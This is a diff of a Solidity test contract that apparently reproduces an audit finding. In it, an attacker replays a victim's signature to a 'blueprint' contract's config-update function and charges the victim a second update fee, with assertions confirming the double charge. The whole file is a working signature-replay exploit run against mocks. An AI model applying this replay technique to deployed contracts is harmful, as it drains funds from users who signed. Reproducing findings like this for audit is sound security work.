@@ -2,77 +2,99 @@
 pragma solidity ^0.8.26;
 
 import "./ExhibitHarness.sol";
-import "../MockERC20.sol";
 
 contract Exploit_112_L03_r1 is ExhibitHarness {
-    MockERC20 internal zeroCostToken;
+    uint256 private constant COST = 100e18;
+    uint256 private constant ALICE_BALANCE = 1000e18;
+    string private constant SERVER = "app.crestal.network";
+    string private constant PROPOSAL = "proposal";
+    string private constant CONFIG = "config-v1";
 
-    function _setupPayments() private {
-        zeroCostToken = new MockERC20();
-
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), 0);
-        blueprint.setUpdateCreateAgentTokenCost(address(mockToken), 100);
-
-        blueprint.addPaymentAddress(address(zeroCostToken));
-        blueprint.setCreateAgentTokenCost(address(zeroCostToken), 0);
-        blueprint.setUpdateCreateAgentTokenCost(address(zeroCostToken), 0);
-    }
-
-    function _createAgent(address alice) private returns (bytes32 requestID) {
-        vm.prank(alice);
-        requestID = blueprint.createAgentWithToken(
-            projectId, "proposal", workerAddress, "server", address(mockToken)
-        );
-    }
-
-    function _firstUpdate(address alice, bytes32 requestID, string memory config1)
-        private
-        returns (bytes memory sig)
-    {
-        address signer;
-        (sig, signer) = generateSignature(projectId, config1, "app.crestal.network");
-        require(signer == alice, "signer mismatch");
-
-        mockToken.mint(alice, 1000);
-        vm.prank(alice);
-        mockToken.approve(address(blueprint), type(uint256).max);
-
-        vm.prank(alice);
-        blueprint.updateWorkerDeploymentConfigWithSig(
-            address(mockToken), projectId, requestID, config1, sig
-        );
-    }
+    address private alice;
+    address private bob;
 
     function exploit() internal override {
+        alice = vm.addr(0xA11CE);
+        bob = address(0xB0B);
+
         _impact("token_decimals", 18);
         _impact("cond_victim_signature", 1);
+        _impact("cond_victim_extra_approval", 1);
 
-        _setupPayments();
+        _setupPayment();
+        _fundAlice();
 
-        address alice = vm.addr(0xA11CE);
-        bytes32 requestID = _createAgent(alice);
+        _victim(alice);
+        _attacker(bob);
+        _protocol(address(blueprint));
 
-        string memory config1 = "config-v1";
-        bytes memory sig = _firstUpdate(alice, requestID, config1);
+        bytes32 requestId = _createAgent();
+        bytes memory sig = _signUpdate();
 
-        vm.prank(workerAddress);
-        blueprint.submitProofOfDeployment(projectId, requestID, "proof1");
+        _firstUpdate(requestId, sig);
+        uint256 afterFirst = mockToken.balanceOf(alice);
 
-        bytes memory replayData = abi.encodeWithSignature(
-            "updateWorkerDeploymentConfigWithSig(address,bytes32,bytes32,string,bytes)",
-            address(zeroCostToken),
+        _replay(requestId, sig);
+
+        assertEq(
+            mockToken.balanceOf(alice),
+            afterFirst - COST,
+            "replay did not charge victim a second time"
+        );
+        assertEq(
+            mockToken.balanceOf(alice),
+            ALICE_BALANCE - 2 * COST,
+            "unexpected victim balance"
+        );
+    }
+
+    function _setupPayment() private {
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setUpdateCreateAgentTokenCost(address(mockToken), COST);
+    }
+
+    function _fundAlice() private {
+        mockToken.mint(alice, ALICE_BALANCE);
+        vm.prank(alice);
+        mockToken.approve(address(blueprint), 2 * COST);
+    }
+
+    function _createAgent() private returns (bytes32 requestId) {
+        vm.prank(alice);
+        requestId = blueprint.createAgentWithToken(
             projectId,
-            requestID,
-            config1,
+            PROPOSAL,
+            workerAddress,
+            SERVER,
+            address(mockToken)
+        );
+    }
+
+    function _signUpdate() private returns (bytes memory) {
+        bytes32 digest = blueprint.getRequestDeploymentDigest(projectId, CONFIG, SERVER);
+        (uint8 v, bytes32 r, bytes32 s) = vm.sign(0xA11CE, digest);
+        return abi.encodePacked(r, s, v);
+    }
+
+    function _firstUpdate(bytes32 requestId, bytes memory sig) private {
+        vm.prank(alice);
+        blueprint.updateWorkerDeploymentConfigWithSig(
+            address(mockToken),
+            projectId,
+            requestId,
+            CONFIG,
             sig
         );
+    }
 
-        bool ok = _bypass("replayWithSubstitutedToken", address(blueprint), replayData);
-        assertTrue(ok, "replay failed");
-
-        vm.prank(workerAddress);
-        blueprint.submitProofOfDeployment(projectId, requestID, "proof2");
-        assertEq(blueprint.getDeploymentProof(requestID), "proof2");
+    function _replay(bytes32 requestId, bytes memory sig) private {
+        vm.prank(bob);
+        blueprint.updateWorkerDeploymentConfigWithSig(
+            address(mockToken),
+            projectId,
+            requestId,
+            CONFIG,
+            sig
+        );
     }
 }
